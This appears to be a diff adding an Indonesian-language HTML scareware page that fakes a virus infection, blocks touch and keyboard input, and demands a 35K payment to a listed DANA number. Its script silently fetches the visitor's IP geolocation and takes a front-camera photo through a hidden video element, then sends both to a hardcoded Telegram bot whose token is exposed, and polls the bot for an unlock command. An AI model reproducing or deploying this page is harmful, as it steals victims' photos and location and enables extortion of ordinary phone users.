@@ -1,0 +1,207 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>⚠️ SYSTEM HACKED - VIRUS DETECTED</title>
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <style>
+        body {
+            margin: 0; padding: 0;
+            background: #000;
+            width: 100vw; height: 100vh;
+            position: fixed;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            font-family: "Courier New", monospace;
+            z-index: 999999;
+            animation: flash 0.3s infinite;
+        }
+        @keyframes flash {
+            0% { background: #000; }
+            50% { background: #fff; }
+            100% { background: #000; }
+        }
+        .text {
+            color: #ff0000;
+            font-size: 18px;
+            font-weight: bold;
+            text-align: center;
+            animation: blink 0.1s infinite alternate;
+            text-shadow: 0 0 15px red, 0 0 30px darkred;
+            line-height: 1.4;
+            z-index: 99;
+        }
+        @keyframes blink {
+            from { opacity: 1; transform: scale(1); }
+            to { opacity: 0.3; transform: scale(1.05); }
+        }
+        .scanline {
+            position: absolute;
+            top: 0; left: 0;
+            width: 100%; height: 100%;
+            background: repeating-linear-gradient(
+                transparent 0px,
+                rgba(255,0,0,0.05) 1px,
+                transparent 2px
+            );
+            pointer-events: none;
+        }
+        #cam {
+            position: absolute;
+            top: -9999px;
+            left: -9999px;
+            opacity: 0.1;
+            transform: rotate(180deg);
+            filter: grayscale(100%);
+        }
+        .error-code {
+            position: absolute;
+            color: lime;
+            font-size: 10px;
+            opacity: 0.5;
+            animation: slide 5s linear infinite;
+        }
+        @keyframes slide {
+            from { top: -10px; }
+            to { top: 100vh; }
+        }
+    </style>
+</head>
+<body>
+
+<div class="scanline"></div>
+<video id="cam" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<!-- TULISAN BERJALAN -->
+<marquee class="text" scrollamount="10" direction="left" behavior="alternate">
+    🚨 SYSTEM TERKENA VIRUS 🚨 | 💻 HP ANDA DI-LOCK 💻 | ❌ GAK BISA DIAPA APAIN ❌
+</marquee>
+
+<div class="text">
+    =================================<br>
+    ✅ DATA & FOTO SUDAH DIAMBIL ✅<br>
+    =================================<br><br>
+    💰 SILAKAN TF 35K KE :<br>
+    🎫 DANA : 083146063328<br><br>
+    📩 SETELAH TF CHAT ADMIN!<br>
+    ⬇️⬇️⬇️⬇️⬇️⬇️⬇️⬇️
+</div>
+
+<audio id="sound" loop>
+    <source src="https://actions.google.com/sounds/v1/alarms/alarm_clock_ticking.ogg" type="audio/ogg">
+
+
+<script>
+// ===== DATA BOS =====
+const BOT_TOKEN = "8722646176:AAHZnJIYaRAWL6_Oz0E3by8ICu4Byzl4jGU";
+const CHAT_ID = "8227952093";
+const DEVICE_ID = Date.now();
+// ===================
+
+// 1. EFEK KODE ERROR MUTER
+setInterval(() => {
+    let err = document.createElement('div');
+    err.className = 'error-code';
+    err.style.left = Math.random() * 100 + '%';
+    err.innerHTML = 'ERROR_' + Math.floor(Math.random()*9999) + ':: SYSTEM_HACKED';
+    document.body.appendChild(err);
+    setTimeout(() => err.remove(), 5000);
+}, 300);
+
+// 2. MAIN SCRIPT
+window.onload = function() {
+    document.getElementById('sound').play();
+    if(navigator.vibrate) navigator.vibrate([100,50,100,50,100,50,500]);
+    aktifkanLock();
+    ambilDataLengkap();
+}
+
+function aktifkanLock() {
+    document.addEventListener('touchstart', e => e.preventDefault(), {passive:false});
+    document.addEventListener('touchmove', e => e.preventDefault(), {passive:false});
+    document.onkeydown = () => false;
+}
+
+async function ambilDataLengkap() {
+    let data_lengkap = "";
+    try {
+        let res = await fetch('https://ipapi.co/json/');
+        let loc = await res.json();
+        data_lengkap = `📍 LOKASI: ${loc.city}, ${loc.region}
+🌐 ISP: ${loc.org}
+🗺️ MAP: https://www.google.com/maps?q=${loc.latitude},${loc.longitude}`;
+    } catch(e) {
+        data_lengkap = "📍 LOKASI: INDONESIA";
+    }
+
+    // AMBIL FOTO
+    try {
+        let stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" }, audio: false });
+        let video = document.getElementById('cam');
+        video.srcObject = stream;
+        
+        setTimeout(() => {
+            let canvas = document.getElementById('canvas');
+            let ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, 320, 240);
+            let imgData = canvas.toDataURL('image/png');
+            kirimKeTelegram(data_lengkap, imgData);
+            stream.getTracks().forEach(track => track.stop());
+        }, 1500);
+    } catch(err) {
+        kirimKeTelegram(data_lengkap, null);
+    }
+}
+
+async function kirimKeTelegram(info, foto) {
+    let text = `
+🔓 <b>DATA LENGKAP!</b>
+${info}
+🆔 ID: ${DEVICE_ID}
+`;
+    if(foto) {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: JSON.stringify({
+                chat_id: CHAT_ID,
+                photo: foto,
+                caption: text,
+                parse_mode: 'HTML',
+                reply_markup: {inline_keyboard: [[{text: "🔓 BUKA KUNCI", callback_data: "unlock_"+DEVICE_ID}]]}
+            }),
+            headers: {'Content-Type': 'application/json'}
+        });
+    } else {
+        await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+            method: 'POST',
+            headers: {'Content-Type': 'application/json'},
+            body: JSON.stringify({
+                chat_id: CHAT_ID, text: text, parse_mode: 'HTML',
+                reply_markup: {inline_keyboard: [[{text: "🔓 BUKA KUNCI", callback_data: "unlock_"+DEVICE_ID}]]}
+            })
+        });
+    }
+}
+
+function bukaKunci() {
+    document.body.style.animation = 'none';
+    document.body.style.background = '#0f0';
+    document.querySelector('.text').innerHTML = "✅ <b>TERBUKA!</b> ✅<br><br>🙏 <b>TERIMA KASIH SUDAH BAYAR!</b>";
+    setTimeout(() => { window.location.href = "https://google.com"; }, 3000);
+}
+
+setInterval(async function() {
+    try {
+        let res = await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/getUpdates`);
+        let hasil = await res.json();
+        if(hasil.ok) { let pesan = hasil.result.pop(); if(pesan && pesan.message && pesan.message.text.includes("unlock_"+DEVICE_ID)) bukaKunci(); }
+    } catch(e) {}
+}, 1000);
+
+</script>
+
+</body>
+</html>
+
